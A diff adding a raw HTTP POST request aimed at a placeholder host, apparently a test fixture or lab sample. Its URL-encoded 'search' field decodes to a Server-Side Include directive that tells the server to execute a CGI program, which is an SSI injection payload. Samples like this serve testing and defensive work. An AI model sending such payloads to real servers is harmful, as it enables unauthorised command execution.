@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 94
+Connection: close
+
+search=%3C%21%2D%2D%23%65%78%65%63%20%63%67%69%3D%22%2F%63%67%69%2D%62%69%6E%2F%78%22%2D%2D%3E
